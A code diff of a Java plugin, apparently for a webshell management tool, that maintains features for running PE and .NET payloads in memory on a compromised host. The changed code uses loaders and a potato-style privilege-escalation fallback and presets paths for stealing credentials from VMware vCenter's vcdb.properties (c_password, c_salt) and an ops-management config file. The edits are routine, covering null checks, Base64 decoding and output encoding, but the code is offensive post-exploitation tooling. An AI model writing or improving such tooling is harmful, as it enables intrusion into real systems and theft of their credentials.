@@ -35,8 +35,8 @@ import javax.swing.JTabbedPane;
 import javax.swing.JTextField;
 import javax.swing.SwingUtilities;
 import javax.swing.Timer;
+import java.util.Base64;
 import org.fife.ui.rtextarea.RTextScrollPane;
-import sun.misc.BASE64Decoder;
 import util.UiFunction;
 import util.automaticBindClick;
 import util.functions;
@@ -323,7 +323,9 @@ public abstract class NewCmd implements Plugin {
             String fileString = selectdFile.getAbsolutePath();
             int readWait = Integer.parseInt(this.readWaitTextField.getText().trim());
             byte[] pe = functions.readInputStreamAutoClose(new FileInputStream(fileString));
-            final String out = new String(this.loader.runPe2(this.executableArgsTextField.getText().trim(), pe, readWait));
+            byte[] outBytes = this.loader.runPe2(this.executableArgsTextField.getText().trim(), pe, readWait);
+            Encoding enc = this.encoding != null ? this.encoding : Encoding.getEncoding(this.shellEntity);
+            final String out = outBytes == null ? "" : (enc != null ? enc.Decoding(outBytes) : new String(outBytes));
             SwingUtilities.invokeLater(() -> this.memoryPeTextArea.append(out));
         } catch (Exception var5) {
             final String msg = var5.getMessage() == null ? var5.getClass().getSimpleName() : var5.getMessage();
@@ -362,7 +364,8 @@ public abstract class NewCmd implements Plugin {
                 this.resultTextArea.append("[!] " + label + " 返回空：目标端没有回显"
                         + "（AsmLoader 未加载 / 位数不符 / 宿主进程起不来）\n");
             } else {
-                this.resultTextArea.append(new String(result));
+                Encoding enc = this.encoding != null ? this.encoding : Encoding.getEncoding(this.shellEntity);
+                this.resultTextArea.append(enc != null ? enc.Decoding(result) : new String(result));
             }
         } catch (Exception e) {
             String msg = e.getMessage() == null ? e.getClass().getSimpleName() : e.getMessage();
@@ -385,7 +388,7 @@ public abstract class NewCmd implements Plugin {
 
     private void BypassExcuteButtonClick(ActionEvent actionEvent) throws IOException {
         String cmdPattern = this.cmdTextField.getText();
-        byte[] decoded = (new BASE64Decoder()).decodeBuffer(cmdPattern);
+        byte[] decoded = Base64.getMimeDecoder().decode(cmdPattern == null ? "" : cmdPattern);
         new String(decoded, "UTF-8");
     }
 
@@ -436,7 +439,7 @@ public abstract class NewCmd implements Plugin {
             default:
                 this.VpathTextField.setText("/etc/vmware-vpx/vcdb.properties");
                 this.vadditionalLabel1.setText("c_password");
-                this.vadditionalLabel1.setText("c_salt");
+                this.vadditionalLabel2.setText("c_salt");
         }
 
     }
@@ -543,6 +546,9 @@ public abstract class NewCmd implements Plugin {
     }
 
     public static String getRootPath(String path) {
+        if (path == null) {
+            return "";
+        }
         path = path.endsWith("/") ? path.substring(0, path.length() - 1) : path;
         int webIndex = path.indexOf("/web");
         return webIndex != -1 ? path.substring(0, webIndex + 4) : path;
@@ -932,20 +938,30 @@ public abstract class NewCmd implements Plugin {
     private String runInfo(String asset, String runArgs) {
         try {
             byte[] pe = functions.readInputStreamAutoClose(NewCmd.class.getResourceAsStream(asset));
+            if (pe == null || pe.length == 0) {
+                return "执行失败: 内置资源缺失: " + asset;
+            }
+            Encoding enc = this.encoding != null ? this.encoding : Encoding.getEncoding(this.shellEntity);
             // 与 UI 同一条链：AsmLoader 在 payload 进程内起宿主并注入 .NET 程序集，
             // 程序自己的 stdout 能顺着 evalFunc 回来。TH_TOOLS(potato) 起进程的
             // STARTUPINFO 标准句柄为 NULL，只会拿回 potato 日志——只作最后兜底。
             this.loader = this.resolveLoader();
             if (this.loader != null) {
                 byte[] result = this.loader.runNetPe(runArgs, pe);
-                return this.encoding.Decoding(result);
+                if (result == null || result.length == 0) {
+                    return "[!] 目标端没有回显（AsmLoader 未加载 / 位数不符 / 宿主进程起不来）";
+                }
+                return enc != null ? enc.Decoding(result) : new String(result);
             }
             // 拿不到 ShellcodeLoader 时兜底: TH_TOOLS 内存执行
             String cn = this.payload.getClass().getName().contains("csharp") ? "shells.plugins.csharp.TH_TOOLS" : "shells.plugins.java.TH_TOOLS";
             TH_TOOLS thTools = (TH_TOOLS) Class.forName(cn).newInstance();
             thTools.init(this.shellEntity);
             byte[] result = thTools.runNetPe(runArgs, pe, 7000, new PrintStream(new ByteArrayOutputStream()));
-            return Encoding.getEncoding(this.shellEntity).Decoding(result);
+            if (result == null || result.length == 0) {
+                return "[!] 目标端没有回显（AsmLoader 未加载 / 位数不符 / 宿主进程起不来）";
+            }
+            return enc != null ? enc.Decoding(result) : new String(result);
         } catch (Exception e) {
             java.io.StringWriter sw = new java.io.StringWriter();
             e.printStackTrace(new java.io.PrintWriter(sw));
@@ -958,10 +974,21 @@ public abstract class NewCmd implements Plugin {
     }
 
     public void init(ShellEntity shellEntity) {
+        if (shellEntity == null) {
+            return;
+        }
         this.shellEntity = shellEntity;
         this.payload = shellEntity.getPayloadModule();
-        Encoding encoding = Encoding.getEncoding(shellEntity);
-        String rootpath = getRootPath(this.payload.currentDir());
+        this.encoding = Encoding.getEncoding(shellEntity);
+        String rootpath = "";
+        if (this.payload != null
+                && !core.ApplicationContext.isHeadlessMode()
+                && !GOptionPane.SUPPRESS_UI) {
+            try {
+                rootpath = getRootPath(this.payload.currentDir());
+            } catch (Throwable ignored) {
+            }
+        }
         this.pathTextField.setText(rootpath + "/opsMgrCenter/conf/config.properties");
         this.VpathTextField.setText("/etc/vmware-vpx/vcdb.properties");
         this.additionalLabel1.setText("c_password");
